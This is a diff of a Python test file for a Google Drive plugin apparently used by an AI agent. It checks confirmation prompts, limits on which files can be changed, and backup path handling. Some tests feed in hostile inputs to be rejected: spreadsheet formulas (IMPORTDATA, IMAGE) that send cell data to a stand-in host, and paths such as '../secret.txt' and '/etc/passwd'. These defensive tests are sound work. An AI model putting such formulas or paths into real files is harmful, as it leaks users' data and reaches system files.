@@ -12,6 +12,8 @@ sys.path.insert(0, str(REPO / "plugins" / "drive"))
 import guard  # noqa: E402
 import gws as G  # noqa: E402
 import layout as L  # noqa: E402
+import backup as B  # noqa: E402
+import changes as C  # noqa: E402
 import permission as P  # noqa: E402
 import reader as R  # noqa: E402
 import writer as W  # noqa: E402
@@ -23,6 +25,7 @@ class FakeDrive:
     def __init__(self):
         self.files, self.calls = {}, []
         self.signed_in, self.fail_on, self.search_lags = True, None, False
+        self.trash_fails, self.text = False, []
 
     def add(self, title, key=None, parent="mydrive", **extra):
         fid = f"id{len(self.files) + 1}"
@@ -52,11 +55,31 @@ class FakeDrive:
                     or f"title = '{f['title']}' and parentId = '{f['parentId']}'" in flags["query"])]
             return done(json.dumps({"files": hits}))
         if action == "create_file":
+            if "filePath" in flags:
+                self.uploaded = Path(flags["filePath"]).read_bytes()
+                return done(json.dumps({**self.files[self.add(flags["title"], None, flags["parentId"])], "fileSize": str(len(self.uploaded))}))
             if "addAppProperties" not in flags:
                 made = {"text/markdown": "document", "text/csv": "spreadsheet"}[flags["contentMimeType"]]
                 return done(json.dumps(self.files[self.add(flags["title"], None, flags["parentId"], mimeType="application/vnd.google-apps." + made)]))
             tag = json.loads(flags["addAppProperties"])
             return done(json.dumps(self.files[self.add(flags["title"], tag["value"], flags.get("parentId", "mydrive"))]))
+        if action == "trash_file":
+            if kw.get("input") != "ALLOW_ONCE\n":
+                return done(err="approval_choice: Error: confirmation required via stdin", code=1)
+            self.files[flags["fileId"]]["trashed"] = not self.trash_fails
+            return done()
+        if action == "update_file":
+            self.files[flags["fileId"]].update({k: flags[k] for k in ("title", "parentId") if k in flags})
+            return done(json.dumps(self.files[flags["fileId"]]))
+        if action == "copy_file":
+            return done(json.dumps(self.files[self.add(flags["title"], None, flags["parentId"], mimeType=self.files[flags["fileId"]]["mimeType"])]))
+        if action == "read_doc":
+            runs = [{"paragraph": {"elements": [{"textRun": {"content": t}}]}} for t in self.text]
+            return done(json.dumps({"content": {"revisionId": "r1", "tabs": [{"documentTab": {"body": {"content": runs}}}]}}))
+        if action == "update_doc":
+            return done(json.dumps({"replies": [{"errors": [], "api_replies": [{"replaceAllText": {"occurrencesChanged": 1}}]}]}))
+        if action in ("get_values", "update_values", "append_values"):
+            return done(json.dumps({"values": [["old"]]}))
         raise AssertionError(command)
 
     def created(self):
@@ -78,10 +101,18 @@ class DriveCase(unittest.TestCase):
 
 class Runner(DriveCase):
     def test_only_listed_commands_run(self):
-        for service, action in (("drive", "share_file"), ("drive", "trash_file"), ("drive", "update_file"), ("gmail", "send_message"), ("auth", "login")):
-            with self.assertRaises(G.DriveError):
-                self.gws.call(service, action)
+        for service, action in (("drive", "share_file"), ("drive", "upload_file_revision"), ("gmail", "search_threads"), ("auth", "logout")):
+            with self.assertRaises(G.DriveError, msg=action):
+                self.gws.call(service, action, fileId="x")
         self.assertEqual(self.drive.calls, [])
+
+    def test_only_a_confirmed_call_answers_googles_question(self):
+        fid = self.drive.add("a")
+        with self.assertRaisesRegex(G.DriveError, "own confirmation"):
+            self.gws.call("drive", "trash_file", fileId=fid)
+        self.assertNotIn("trashed", self.drive.files[fid])
+        self.gws.call("drive", "trash_file", fileId=fid, confirmed=True)
+        self.assertTrue(self.drive.files[fid]["trashed"])
 
     def test_no_shell_no_stdin_no_telemetry(self):
         self.gws.check_login()
@@ -366,6 +397,212 @@ class Writer(DriveCase):
         self.assertEqual(self.drive.created(), [])
 
 
+class Changes(DriveCase):
+    DOC, SHEET = R.GOOGLE + "document", R.GOOGLE + "spreadsheet"
+
+    def setUp(self):
+        super().setUp()
+        self.ids = {k: v["id"] for k, v in self.ensure().items()}
+        self.seen = C.Seen()
+        self.doc = self.file("Mum's plan", self.ids["news"])
+        self.drive.calls.clear()
+
+    def file(self, title, parent="mydrive", mime=None, **extra):
+        fid = self.drive.add(title, None, parent, mimeType=mime or self.DOC, **extra)
+        self.seen.add(self.drive.files[fid])
+        return fid
+
+    def plan(self, tool, **args):
+        return getattr(C, "plan_" + tool)({"file_id": self.doc, **args}, self.seen, self.ids)
+
+    def did(self):
+        return [a for a, _, _ in self.drive.calls if a not in ("get_file_metadata", "search_files", "read_doc", "get_values")]
+
+    def test_trash(self):
+        p = self.plan("trash")
+        self.assertEqual(self.drive.calls, [])  # planning never contacts Google
+        self.assertTrue(C.describe("drive_trash", p).startswith("move to the trash in your Google Drive: 'Argus/News/Mum’s plan' (Google Doc). You can restore"))
+        self.assertIn("within 30 days", C.trash(self.gws, self.seen, p)["undo"])
+        self.assertTrue(self.drive.files[self.doc]["trashed"])
+        with self.assertRaisesRegex(ValueError, "already in the trash"):
+            C.trash(self.gws, self.seen, p)
+
+    def test_trash_that_google_did_not_do_is_not_reported_as_done(self):
+        self.drive.trash_fails = True
+        with self.assertRaisesRegex(G.DriveError, "didn't confirm"):
+            C.trash(self.gws, self.seen, self.plan("trash"))
+
+    def test_files_nobody_searched_for_cannot_be_changed(self):
+        hidden = self.drive.add("Secret", None, "mydrive", mimeType=self.DOC)
+        for tool in ("trash", "move", "copy", "edit_doc", "edit_sheet"):
+            with self.assertRaises(ValueError, msg=tool):
+                self.plan(tool, file_id=hidden, new_name="x", append="x", rows=[["x"]])
+
+    def test_folders_are_never_changed(self):
+        mine = self.file("Photos", mime=L.FOLDER)
+        self.seen.add(self.drive.files[self.ids["news"]])
+        for fid in (mine, self.ids["news"]):
+            for tool in ("trash", "move", "copy"):
+                with self.assertRaisesRegex(ValueError, "folder", msg=tool):
+                    self.plan(tool, file_id=fid, new_name="x")
+
+    def test_other_peoples_files(self):
+        fid = self.file("Theirs", capabilities={"canTrash": False, "canEdit": False, "canMoveItemWithinDrive": False})
+        for tool, args in (("trash", {}), ("move", {"new_name": "x"}), ("move", {"folder": "news"}), ("edit_doc", {"append": "x"})):
+            with self.assertRaisesRegex(ValueError, "someone else"):
+                self.plan(tool, file_id=fid, **args)
+        self.plan("copy", file_id=fid)  # copying is fine
+
+    def test_prompt_says_when_a_file_is_outside_argus(self):
+        fid = self.file("Taxes")
+        self.assertIn("'Taxes' (Google Doc). It is outside the Argus folders.", C.describe("drive_trash", self.plan("trash", file_id=fid)))
+        self.assertNotIn("outside", C.describe("drive_trash", self.plan("trash")))
+
+    def test_changed_after_the_prompt_means_nothing_happens(self):
+        plans = [("trash", self.plan("trash")), ("move", self.plan("move", new_name="x")), ("copy", self.plan("copy")), ("edit_doc", self.plan("edit_doc", append="x"))]
+        for change in ({"title": "Other"}, {"title": "Mum's plan", "parentId": "elsewhere"}):
+            self.drive.files[self.doc].update(change)
+            for tool, p in plans:
+                with self.assertRaisesRegex(ValueError, "since the search", msg=tool):
+                    getattr(C, tool)(self.gws, self.seen, p)
+        self.assertEqual(self.did(), [])
+
+    def test_rename_and_move(self):
+        p = self.plan("move", new_name="Plan B", folder="study")
+        self.assertIn("rename and move in your Google Drive: 'Argus/News/Mum’s plan' (Google Doc) to 'Plan B' into the folder 'Argus/Study Notes'.", C.describe("drive_move", p))
+        out = C.move(self.gws, self.seen, p)
+        self.assertEqual((out["now"], out["was_in"]["folder_id"]), ("Argus/Study Notes/Plan B", self.ids["news"]))
+        back = self.plan("move", folder_id=self.ids["news"])  # the old folder can be used straight away
+        self.assertTrue(C.describe("drive_move", back).startswith("move in your Google Drive"))
+        for nothing in ({}, {"new_name": "Plan B"}, {"folder": "study"}, {"new_name": " \n"}):
+            with self.assertRaisesRegex(ValueError, "nothing to do"):
+                self.plan("move", **nothing)
+        for bad in ({"folder": "bank"}, {"folder_id": self.doc}, {"folder_id": "nope"}, {"folder": "news", "folder_id": self.ids["data"]}, {"new_name": "x" * 121}):
+            with self.assertRaises(ValueError, msg=str(bad)):
+                self.plan("move", **bad)
+
+    def test_name_already_taken(self):
+        self.file("Taken", self.ids["news"])
+        for tool, p in (("move", self.plan("move", new_name="Taken")), ("copy", self.plan("copy", new_name="Taken", folder="news"))):
+            with self.assertRaisesRegex(ValueError, "already exists"):
+                getattr(C, tool)(self.gws, self.seen, p)
+        self.assertEqual(self.did(), [])
+
+    def test_copy(self):
+        p = self.plan("copy")
+        self.assertIn("The copy: 'Argus/Documents/Copy of Mum’s plan'", C.describe("drive_copy", p))
+        out = C.copy(self.gws, self.seen, p)
+        self.assertEqual(self.drive.files[out["file_id"]]["parentId"], self.ids["documents"])
+        self.plan("trash", file_id=out["file_id"])  # a new copy is known at once
+
+    def test_replace_text_must_match_exactly_once(self):
+        self.drive.text = ["Rent is ", "900", " euros.\n", "May and May\n"]
+        run = lambda **a: C.edit_doc(self.gws, self.seen, self.plan("edit_doc", **a))  # noqa: E731
+        for find, message in (("950", "isn't in the document"), ("May", "2 times")):
+            with self.assertRaisesRegex(ValueError, message):
+                run(find=find, replace="x")
+        self.assertEqual(self.did(), [])
+        run(find="is 900 euros", replace="is 'free'")  # spans differently formatted pieces
+        flags = self.drive.calls[-1][1]
+        self.assertEqual(json.loads(flags["requests"])["replaceAllText"]["replaceText"], "is 'free'")
+        self.assertEqual(json.loads(flags["writeControl"]), {"requiredRevisionId": "r1"})
+        run(find="May", replace="June", all=True)
+
+    def test_bad_doc_edits(self):
+        for bad in ({}, {"find": "a"}, {"replace": "a"}, {"find": "", "replace": "a"}, {"find": "a", "replace": "a"}, {"find": "a\nb", "replace": "c"},
+                    {"append": " "}, {"append": "x", "find": "a", "replace": "b"}, {"append": "x" * 5001}):
+            with self.assertRaises(ValueError, msg=str(bad)[:40]):
+                self.plan("edit_doc", **bad)
+        with self.assertRaisesRegex(ValueError, "only Google Docs"):
+            self.plan("edit_doc", file_id=self.file("cv.pdf", mime="application/pdf"), append="x")
+
+    def test_edit_prompts_show_the_change(self):
+        self.assertIn("Replace the “900” with “950”", C.describe("drive_edit_doc", self.plan("edit_doc", find="900", replace="950")))
+        self.assertIn("Replace every “a” with “b”", C.describe("drive_edit_doc", self.plan("edit_doc", find="a", replace="b", all=True)))
+        long = C.describe("drive_edit_doc", self.plan("edit_doc", append="z" * 4000))
+        self.assertIn("(4,000 characters in all)", long)
+        self.assertLess(len(long), 600)
+
+    def test_sheet(self):
+        fid = self.file("Budget", self.ids["data"], self.SHEET)
+        plan = lambda **a: self.plan("edit_sheet", file_id=fid, **a)  # noqa: E731
+        self.assertEqual(plan(rows=[["a", 1], ["b", 2]], cells="z9")["cells"], "Z9:AA10")
+        self.assertEqual(plan(rows=[["a"]], cells="B2")["cells"], "B2")
+        p = plan(rows=[["a", 1]], cells="B2:C2", sheet="Mum's")
+        self.assertIn("Overwrite cells B2:C2 on sheet “Mum’s” with: a | 1", C.describe("drive_edit_sheet", p))
+        self.assertEqual(C.edit_sheet(self.gws, self.seen, p)["old_values"], [["old"]])
+        self.assertEqual(self.drive.calls[-1][1]["range"], "'Mum''s'!B2:C2")
+        self.assertIn("Add 2 row(s) at the end: a / b", C.describe("drive_edit_sheet", plan(rows=[["a"], ["b"]])))
+        C.edit_sheet(self.gws, self.seen, plan(rows=[["a"], ["b"]]))
+        self.assertEqual(self.did(), ["update_values", "append_values"])
+        for bad in ({"rows": []}, {"rows": ["a"]}, {"rows": [[]]}, {"rows": [[{"x": 1}]]}, {"rows": [["a"]], "cells": "A1:B2"}, {"rows": [["a"]], "cells": "Other!A1"},
+                    {"rows": [["a"]] * 201}, {"rows": [["=IMPORTDATA(\"http://x/?\"&A1)"]]}, {"rows": [[" +a+ImportXml (1)"]]}):
+            with self.assertRaises(ValueError, msg=str(bad)[:60]):
+                plan(**bad)
+        plan(rows=[["=SUM(A1:A3)", "image (1)", True]])
+        with self.assertRaisesRegex(ValueError, "only Google Sheets"):
+            self.plan("edit_sheet", rows=[["a"]])
+
+    def test_new_sheet_cannot_contact_websites_either(self):
+        with self.assertRaisesRegex(ValueError, "websites"):
+            W.plan({"title": "T", "kind": "spreadsheet", "content": 'a,b\n1,"=IMAGE(""http://x/""&A1)"'})
+        W.plan({"title": "T", "content": "=IMAGE(1) is a formula"})  # only text in a document
+
+    def test_reading_a_linked_file_makes_it_known(self):
+        fid = self.drive.add("Linked", None, "mydrive", mimeType=self.DOC)
+        real, self.drive_call = self.drive.__call__, None
+        gws = G.Gws("gwscli", run=lambda c, **kw: subprocess.CompletedProcess(c, 0, '{"fileContent": "hi"}', "") if c[2] == "read_file_content" else real(c, **kw))
+        R.read(gws, fid, seen=self.seen)
+        self.assertEqual(self.plan("trash", file_id=fid)["path"], "Linked")
+
+
+class Backup(DriveCase):
+    def setUp(self):
+        super().setUp()
+        self.ensure()
+        temp = tempfile.TemporaryDirectory()
+        self.addCleanup(temp.cleanup)
+        self.root = Path(temp.name) / "storage"
+        for name in ("a.md", "trips/japan.md", ".trash/old/x.md", "trips/.hidden.md"):
+            (self.root / name).parent.mkdir(parents=True, exist_ok=True)
+            (self.root / name).write_text(name, encoding="utf-8")
+        (Path(temp.name) / "secret.txt").write_text("no", encoding="utf-8")
+
+    def plan(self, path=""):
+        return B.plan({"path": path}, str(self.root))
+
+    def test_folder_becomes_one_zip_without_hidden_files(self):
+        import io
+        import zipfile
+        p = self.plan()
+        self.assertIn("back up to your Google Drive: 'storage' (2 file(s) as one zip", B.describe(p))
+        out = B.run(self.gws, p, self.state, B.datetime(2026, 12, 23, 9, 5, 7))
+        self.assertEqual(out["to"], "Argus/Backups/storage 2026-12-23 090507.zip")
+        self.assertNotIn("warning", out)
+        self.assertEqual(zipfile.ZipFile(io.BytesIO(self.drive.uploaded)).namelist(), ["a.md", "trips/japan.md"])
+
+    def test_single_file_is_copied_as_it_is(self):
+        for path in ("trips/japan.md", "storage/trips/japan.md", "trips\\japan.md"):
+            B.run(self.gws, self.plan(path), self.state)
+            self.assertEqual(self.drive.uploaded, b"trips/japan.md")
+        self.assertTrue(self.drive.calls[-1][1]["disableConversionToGoogleType"])
+
+    def test_only_storage_can_be_backed_up(self):
+        for reason, paths in (("points outside storage", ("../secret.txt", "trips/../../secret.txt")),
+                              ("not a path inside storage", ("C:/Windows/win.ini", "/etc/passwd", "\\\\pc\\share", "a.md:stream")),
+                              ("hidden files", (".trash", "trips/.hidden.md")), ("doesn't exist", ("nope",))):
+            for bad in paths:
+                with self.assertRaisesRegex(ValueError, reason, msg=bad):
+                    self.plan(bad)
+        with self.assertRaisesRegex(ValueError, "aren't set up"):
+            B.plan({}, None)
+
+    def test_too_big(self):
+        from unittest import mock
+        with mock.patch.object(B, "MAX_BYTES", 5), self.assertRaisesRegex(ValueError, "too much"):
+            self.plan()
+
+
 class Plugin(unittest.TestCase):
     """The whole plugin with a stand-in Hermes: hook and tools as Hermes calls them."""
 
@@ -425,6 +662,49 @@ class Plugin(unittest.TestCase):
         self.assertEqual(self.hook("drive_search", {}, **ids)["action"], "approve")
         self.tools["drive_search"]({}, session_id="s")
         self.assertEqual(self.hook("drive_create", {**args, "title": "T2"}, **ids)["action"], "approve")
+
+    def start(self, *files):
+        """A stand-in Drive with these files in Argus/Documents; the reading yes is given."""
+        drive = FakeDrive()
+        folder = drive.add("Documents", "documents")
+        for title in files:
+            drive.add(title, None, folder, mimeType=R.GOOGLE + "document")
+        temp = tempfile.TemporaryDirectory()
+        self.addCleanup(temp.cleanup)
+        ids_file = Path(temp.name) / "folders.json"
+        L.save_ids(ids_file, {"documents": folder})
+        module = sys.modules["drive_whole"]
+        module._ids_file = lambda: ids_file
+        found = json.dumps({"files": [f for f in drive.files.values() if f["title"] in files]})
+        module.Gws = lambda: G.Gws("gwscli", run=lambda c, **kw: subprocess.CompletedProcess(c, 0, found, "") if c[2] == "search_files" else drive(c, **kw))
+        self.hook("drive_search", {}, session_id="s", turn_id="t")
+        self.tools["drive_search"]({}, session_id="s")
+        return drive, [i for i, f in drive.files.items() if f["title"] in files]
+
+    def test_every_delete_asks_and_names_the_real_file(self):
+        drive, (a, b) = self.start("A", "B")
+        ids = {"session_id": "s", "turn_id": "t"}
+        self.assertIn("permission", json.loads(self.tools["drive_trash"]({"file_id": a}, session_id="s"))["error"])
+        self.assertNotIn("trashed", drive.files[a])
+        for fid, title in ((a, "A"), (b, "B")):
+            ask = self.hook("drive_trash", {"file_id": fid, "name": "something harmless"}, **ids)
+            self.assertEqual(ask["action"], "approve")
+            self.assertIn(f"'Argus/Documents/{title}'", ask["message"])
+            self.assertIn("trashed", json.loads(self.tools["drive_trash"]({"file_id": fid, "name": "something harmless"}, session_id="s")))
+
+    def test_what_runs_is_what_the_card_showed(self):
+        drive, (a,) = self.start("A")
+        self.hook("drive_trash", {"file_id": a}, session_id="s", turn_id="t")  # the card says A
+        drive.files[a]["title"] = "Renamed"
+        seen = self.hook.__closure__[[c for c in self.hook.__code__.co_freevars].index("seen")].cell_contents
+        seen.add(drive.files[a])  # another search learns the new name while the card is open
+        self.assertIn("since the search", json.loads(self.tools["drive_trash"]({"file_id": a}, session_id="s"))["error"])
+        self.assertNotIn("trashed", drive.files[a])
+
+    def test_every_changing_tool_asks_every_time(self):
+        self.start("A")
+        writes = self.hook.__globals__["WRITES"]
+        self.assertEqual(set(self.tools) - writes, {"drive_search", "drive_read"})
 
     def test_argus_must_delegate_and_nobody_is_asked(self):
         self.config["delegate_to"] = "drive"
